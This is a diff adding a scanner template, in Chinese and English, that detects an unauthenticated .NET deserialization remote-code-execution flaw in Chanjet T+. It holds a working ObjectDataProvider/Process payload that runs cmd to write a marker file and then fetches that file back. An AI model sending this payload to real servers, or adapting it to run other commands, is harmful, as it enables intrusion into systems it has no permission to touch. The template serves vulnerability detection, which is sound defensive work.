@@ -1,0 +1,105 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-txt-chanjet-tplus-getstorewarehouse-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: POST
+      Url: /tplus/ajaxpro/Ufida.T.CodeBehind.PriorityLevel,AppCode.ashx?method=GetstoreWarehouseByStore
+      Headers: |-
+        Content-Type: text/json
+        X-Ajaxpro-Method: GetstoreWarehouseByStore
+      PostData: '{"storeID":{"__type":"System.Windows.Data.ObjectDataProvider,PresentationFramework,Version=4.0.0.0,Culture=neutral,PublicKeyToken=31bf3856ad364e35","MethodName":"Start","ObjectInstance":{"__type":"System.Diagnostics.Process,System,Version=4.0.0.0,Culture=neutral,PublicKeyToken=b77a5c561934e089","StartInfo":{"__type":"System.Diagnostics.ProcessStartInfo,System,Version=4.0.0.0,Culture=neutral,PublicKeyToken=b77a5c561934e089","FileName":"cmd","Arguments":"/c echo ts7f3a9c2e8b1d4p6> C:/Progra~2/Chanjet/TPlusStd/Website/ts7f3a9c2e8b1d4p6.txt"}}}}'
+      AdditionalParams: ""
+      Remark: 借助 ObjectDataProvider 反序列化执行 cmd，仅向站点根目录写入标记文本文件
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /ts7f3a9c2e8b1d4p6.txt
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取写入的标记文件，确认命令真实执行
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-502
+CvssScore: "9.8"
+Fingerprint: 畅捷通 T+
+Lang:
+    - csharp
+Tags:
+    - rce
+    - deserialization
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: 畅捷通 T+ GetStoreWarehouseByStore 反序列化远程代码执行（取回验证）
+        Description: |
+            畅捷通 T+ 的 /tplus/ajaxpro/Ufida.T.CodeBehind.PriorityLevel,AppCode.ashx 接口在
+            GetStoreWarehouseByStore 方法中对 storeID 参数做 .NET 反序列化且未做鉴权，
+            可构造 System.Windows.Data.ObjectDataProvider 触发任意进程启动，实现未授权
+            远程命令执行。
+            判定依据（两步取回验证）：第 1 步通过该接口执行 cmd /c echo，仅向站点根目录写入
+            含固定标记 ts7f3a9c2e8b1d4p6 的文本文件；第 2 步 GET 该文件，只有命令真实执行、
+            标记被写盘并可回取才判定命中，不依赖接口报错信息，误报率低。
+            已知边界：默认按 T+ 标准安装路径 C:/Progra~2/Chanjet/TPlusStd/Website/ 写入，
+            自定义安装路径的目标可能写入失败（此时不命中，不产生误报）。
+        Solution: |
+            升级畅捷通 T+ 至官方最新补丁；在 ajaxpro 通道上增加鉴权，
+            禁用 storeID 参数的 ObjectDataProvider 类型解析。
+        AffectedProducts: ""
+    en:
+        Name: Chanjet T+ GetStoreWarehouseByStore Deserialization RCE (Fetch-back Verify)
+        Description: |
+            The /tplus/ajaxpro/Ufida.T.CodeBehind.PriorityLevel,AppCode.ashx endpoint of Chanjet
+            T+ deserializes the storeID parameter in GetStoreWarehouseByStore without
+            authentication. A crafted System.Windows.Data.ObjectDataProvider triggers arbitrary
+            process creation, leading to unauthenticated remote command execution.
+            Detection (two-step fetch-back): step 1 executes cmd /c echo through the endpoint,
+            only writing a text file containing the fixed marker ts7f3a9c2e8b1d4p6 to the web
+            root; step 2 GETs that file. A hit requires the command to actually run, the marker to
+            be written and retrievable — not relying on endpoint error messages, so false
+            positives are minimal.
+            Known limits: writes to the default install path C:/Progra~2/Chanjet/TPlusStd/Website/;
+            custom install paths may fail the write (no hit, no false positive).
+        Solution: |
+            Upgrade Chanjet T+ to the latest official patch; add authentication to the ajaxpro
+            channel and disable ObjectDataProvider type resolution for the storeID parameter.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
